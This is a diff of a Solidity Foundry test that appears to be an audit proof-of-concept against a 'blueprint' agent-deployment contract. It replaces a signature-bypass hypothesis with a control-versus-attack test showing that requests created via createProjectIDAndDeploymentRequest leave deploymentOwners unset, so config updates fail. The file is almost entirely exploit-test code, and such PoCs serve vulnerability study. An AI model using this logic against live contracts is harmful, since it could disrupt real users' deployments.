@@ -1,57 +1,45 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_293_L11_r1 is ExhibitHarness {
-    function _createRequest(address user, bytes32 pid, string memory proposal, string memory url)
-        private
-        returns (bytes32 requestID)
-    {
-        vm.prank(user);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, url);
-    }
-
-    function _pickup(address worker, bytes32 pid, bytes32 requestID) private {
-        vm.prank(worker);
-        blueprint.submitDeploymentRequest(pid, requestID);
-    }
+    address internal constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    address internal constant USER = address(0xCAFE);
+    address internal constant ATTACKER = address(0xB0B);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _attacker(ATTACKER);
 
-        // Admin enables the payment token so updateWorkerDeploymentConfigCommon passes its token check.
         blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
 
-        uint256 pk = 0xA11CE;
-        address user = vm.addr(pk);
-        bytes32 pid = keccak256("direct-deployment-request");
-        string memory proposal = "proposal";
-        string memory url = "server";
-        string memory updated = "updated-config";
+        bytes4 sel = bytes4(keccak256("updateWorkerDeploymentConfig(address,bytes32,bytes32,string)"));
 
-        bytes32 requestID = _createRequest(user, pid, proposal, url);
-        _pickup(workerAddress, pid, requestID);
+        // Control: request created via createAgentWithToken records deploymentOwners
+        bytes32 pidA = bytes32(uint256(0xA1));
+        vm.prank(USER);
+        bytes32 ridA = blueprint.createAgentWithToken(pidA, "propA", WORKER, "urlA", address(mockToken));
 
-        // The creator signs the update payload; a relayer submits it through the signature entry point.
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, updated, "app.crestal.network");
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+        bytes memory dataA = abi.encodeWithSelector(sel, address(mockToken), pidA, ridA, "cfgA");
+        vm.prank(USER);
+        bool okBefore = _probe("updateConfig", address(blueprint), dataA);
+        assertTrue(okBefore, "control update should succeed");
 
-        address relayer = address(0xBEEF);
-        vm.prank(relayer);
-        (bool ok,) = address(blueprint).call(
-            abi.encodeWithSelector(
-                blueprint.updateWorkerDeploymentConfigWithSig.selector,
-                address(mockToken),
-                pid,
-                requestID,
-                updated,
-                sig
-            )
-        );
+        // Attack: create request via createProjectIDAndDeploymentRequest (owner unset)
+        bytes32 pidB = bytes32(uint256(0xB2));
+        vm.prank(ATTACKER);
+        bytes32 ridB = blueprint.createProjectIDAndDeploymentRequest(pidB, "propB", "urlB");
 
-        // Hypothesis: the signature path bypasses the missing deploymentOwners entry.
-        assertTrue(ok, "WithSig update did not bypass missing deployment owner");
+        // Worker picks up the request so update is otherwise permitted
+        vm.prank(WORKER);
+        blueprint.submitDeploymentRequest(pidB, ridB);
+
+        bytes memory dataB = abi.encodeWithSelector(sel, address(mockToken), pidB, ridB, "cfgB");
+        vm.prank(ATTACKER);
+        bool okAfter = _probe("updateConfig", address(blueprint), dataB);
+        assertFalse(okAfter, "vulnerable: update should fail due to unset deploymentOwners");
     }
 }
